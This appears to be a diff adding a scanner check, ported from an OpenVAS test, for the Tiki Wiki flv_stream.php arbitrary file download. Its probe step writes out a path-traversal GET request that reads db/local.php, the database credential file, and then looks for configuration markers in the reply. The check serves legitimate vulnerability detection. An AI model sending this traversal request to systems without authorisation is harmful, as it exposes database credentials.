@@ -1,0 +1,96 @@
+# Tiki Wiki CMS Groupware vendor/player/flv/flv_stream.php arbitrary file download (July 2016)
+#
+# The FLV streaming helper of Tiki Wiki returns any file whose relative path is given in the "file" parameter, so
+# db/local.php, the database configuration file, can be downloaded by anyone.
+#
+# Detection (read-only, QoD 75): per install folder (web root, /tiki, /tikiwiki, /tiki-wiki, /wiki), a raw HTTP/1.0 GET
+# of vendor/player/flv/flv_stream.php?file=../../../db/local.php&position=0 must answer with "dbversion_tiki" and one of
+# "user_tiki", "host_tiki", "dbs_tiki". Control: the same request for a random absent file db/<random>.php must be
+# answered by an HTTP reply that holds none of these markers. The configuration content is never stored, only a marker
+# check.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_tiki_wiki_cms_arbitrary_file_download_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control, and the usual folders are tried without prior detection.
+uid: 5c92e1b7-3a06-4d8f-b147-f60d2e9a8c35
+name: "Tiki Wiki CMS flv_stream.php arbitrary file download"
+description: |
+  Detects the arbitrary file download in vendor/player/flv/flv_stream.php of Tiki Wiki CMS Groupware, where the file
+  parameter selects a file relative to the application and its content is returned, including the database
+  configuration db/local.php.
+
+  Under the web root and the usual Tiki folders, the check requests db/local.php through the script and reports the
+  folder when the reply carries the configuration markers (dbversion_tiki plus a user, host or database variable),
+  while the same request for a random absent file does not. The content of the file is never stored.
+cves: []
+cvss: 5.0
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [tiki, tikiwiki, file-download, flv-stream]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ name: "noctis" + rand_hex(6) }
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/tiki", "/tikiwiki", "/tiki-wiki", "/wiki"]
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/vendor/player/flv/flv_stream.php?file=../../../db/local.php&position=0 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: res
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/vendor/player/flv/flv_stream.php?file=../../../db/{{q.name}}.php&position=0 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "res.connected"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let sig = |s| s.contains("dbversion_tiki") && (s.contains("user_tiki") || s.contains("host_tiki") || s.contains("dbs_tiki"));
+      let r = if type_of(res.banner) == "string" { res.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      ctl.connected && ereg("^HTTP/1\\.[01] ", c) && sig.call(r) && !sig.call(c)
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "Tiki Wiki CMS flv_stream.php arbitrary file download"
+        description: "Under {{dir}} on port {{port}}, vendor/player/flv/flv_stream.php returned the Tiki database configuration file db/local.php (its markers came back), while a random absent file did not: anyone can download files of the installation, including the database credentials."
+        remediation: "Update Tiki Wiki CMS Groupware to a version that fixes the flv_stream.php player, or remove the vendor/player folder."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/vendor/player/flv/flv_stream.php?file=../../../db/local.php returned the Tiki configuration markers on port {{port}}; a random absent file did not"
+      stop: true
